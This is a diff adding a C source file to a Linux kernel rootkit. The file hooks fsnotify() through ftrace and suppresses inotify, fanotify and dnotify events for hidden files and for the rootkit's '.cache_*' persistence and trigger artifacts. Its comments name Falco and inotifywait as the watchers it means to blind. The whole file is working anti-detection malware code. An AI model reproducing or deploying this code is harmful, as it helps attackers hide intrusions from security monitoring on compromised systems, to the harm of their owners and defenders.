@@ -1,0 +1,100 @@
+#include "../include/core.h"
+#include "../ftrace/ftrace_helper.h"
+#include "../include/hiding_directory_def.h"
+
+/*
+ * fsnotify hook — suppress inotify/fanotify events for hidden files.
+ *
+ * fsnotify() is the single dispatch point for ALL filesystem notification
+ * events (inotify, fanotify, dnotify).  Hooking it once covers all watchers
+ * including Falco (fanotify FAN_OPEN_EXEC_PERM) and inotifywait (inotify).
+ *
+ * fsnotify is NOT a syscall — it uses normal C calling convention.
+ * The hook must match the original signature exactly (not pt_regs).
+ *
+ * Signature (stable from kernel 5.9 through 6.12+):
+ *   int fsnotify(__u32 mask, const void *data, int data_type,
+ *                struct inode *dir, const struct qstr *file_name,
+ *                struct inode *inode, u32 cookie);
+ */
+
+/* data_type constants from include/linux/fsnotify_backend.h (stable 5.9+).
+ * Defined locally to avoid pulling in the full fsnotify backend header. */
+#define NCH_FSNOTIFY_EVENT_PATH   1
+#define NCH_FSNOTIFY_EVENT_INODE  2
+
+static int (*orig_fsnotify)(__u32, const void *, int,
+                            struct inode *, const struct qstr *,
+                            struct inode *, u32);
+
+/*
+ * Check a kernel-space dentry/file name against suppression criteria.
+ * Returns true if the notification event should be silently dropped.
+ */
+static notrace bool notify_name_hidden(const char *name)
+{
+    int i;
+
+    if (!name)
+        return false;
+
+    /* Match the same hidden_patterns used by directory/stat/TCP hiding. */
+    for (i = 0; hidden_patterns[i]; i++) {
+        if (strstr(name, hidden_patterns[i]))
+            return true;
+    }
+
+    /* Artifact files not covered by hidden_patterns: trigger tmpfile
+     * (.cache_ld), persistence dir (.cache_sys), unlock (.cache_unlock).
+     * Prefix-match covers all .cache_* artifacts the rootkit creates. */
+    if (name[0] == '.' && strncmp(name + 1, "cache_", 6) == 0)
+        return true;
+
+    return false;
+}
+
+static notrace int hook_fsnotify(__u32 mask, const void *data, int data_type,
+                                 struct inode *dir,
+                                 const struct qstr *file_name,
+                                 struct inode *inode, u32 cookie)
+{
+    /* Fast path: most child-event notifications carry file_name. */
+    if (file_name && notify_name_hidden(file_name->name))
+        return 0;
+
+    /* Fallback: when a direct inode watch fires (e.g. inotifywait on the
+     * file itself), file_name is NULL but data carries the dentry/path. */
+    if (!file_name && data) {
+        const char *dname = NULL;
+
+        if (data_type == NCH_FSNOTIFY_EVENT_PATH) {
+            const struct path *p = data;
+            if (p->dentry)
+                dname = p->dentry->d_name.name;
+        }
+        /* FSNOTIFY_EVENT_INODE: struct inode*, no name available. */
+
+        if (dname && notify_name_hidden(dname))
+            return 0;
+    }
+
+    return orig_fsnotify(mask, data, data_type, dir, file_name,
+                         inode, cookie);
+}
+
+static struct ftrace_hook hooks[] = {
+    HOOK("fsnotify", hook_fsnotify, &orig_fsnotify),
+};
+
+notrace int hiding_notify_init(void)
+{
+    /* Best-effort: fsnotify is internal and may be absent when
+     * CONFIG_FSNOTIFY=n.  Never fail module load for this. */
+    fh_install_hooks_optional(hooks, ARRAY_SIZE(hooks));
+    return 0;
+}
+
+notrace void hiding_notify_exit(void)
+{
+    fh_remove_hooks(hooks, ARRAY_SIZE(hooks));
+}
